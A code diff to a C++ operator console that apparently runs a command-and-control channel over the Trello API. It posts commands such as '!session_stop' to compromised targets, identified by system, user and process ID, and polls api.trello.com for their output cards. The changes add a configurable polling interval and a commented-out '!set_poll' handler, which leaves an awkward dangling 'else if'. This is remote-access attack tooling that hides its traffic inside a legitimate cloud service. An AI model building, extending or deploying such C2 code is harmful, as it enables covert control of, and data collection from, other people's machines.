@@ -39,6 +39,7 @@ struct Target {
     std::string resListId;
     std::string activeStatus;
     std::string lastHeartbeat;
+    int pollIntervalSecs = 5;
 };
 
 // Target map: key = "SystemName|UserName|PID", value = Target struct
@@ -468,7 +469,19 @@ int main() {
             if (cmd.empty())
                 continue;
 
-            if (cmd == "exit" || cmd == "quit") {
+            // if (cmd.rfind("!set_poll ", 0) == 0) {
+            //     try {
+            //         int secs = std::stoi(cmd.substr(10));
+            //         if (secs < 1) secs = 1;
+            //         tgt.pollIntervalSecs = secs;
+            //         PostCommandToTarget(tgt.cmdListId, "!set_poll " + std::to_string(secs));
+            //         break;
+            //     } catch (...) {
+            //         std::cout << "[!] Invalid interval. Use: !set_poll <seconds>\n";
+            //     }
+            // }
+
+            else if (cmd == "exit" || cmd == "quit") {
                 // Gracefully stop the session
                 PostCommandToTarget(tgt.cmdListId, "!session_stop");
                 // Optionally read the stop confirmation (or ignore)
@@ -482,16 +495,12 @@ int main() {
 
             // Wait a moment, then fetch & print output
             // (simple polling: try a few times)
-            const int maxTries = 10;
+            const int maxTries = 5;
             bool gotOutput = false;
             for (int i = 0; i < maxTries; ++i) {
-                std::this_thread::sleep_for(std::chrono::seconds(3));
+                std::this_thread::sleep_for(std::chrono::seconds(tgt.pollIntervalSecs));
                 // FetchAllResultsForTarget prints all found output and deletes the cards
                 // If any output was printed, we consider the command done.
-                // We’ll capture the fact that it printed something by checking if there were cards.
-                // A simpler way: use a modified FetchAllResultsForTarget that returns a bool.
-                // For brevity, we rely on the fact that FetchAllResultsForTarget will print immediately.
-                // We'll check if we got any cards using a dummy card extraction.
                 std::string listPath = "/1/lists/" + tgt.resListId + "/cards?filter=open";
                 std::wstring wListPath = BuildPath(listPath);
                 std::string cardsJson = HttpGet(L"api.trello.com", wListPath.c_str());
@@ -504,9 +513,6 @@ int main() {
                             break;
                         }
                     }
-                }
-                if (!gotOutput) {
-                    std::cout << "[!] No response after " << i * 3 << " seconds.\n";
                 }
             }
         }
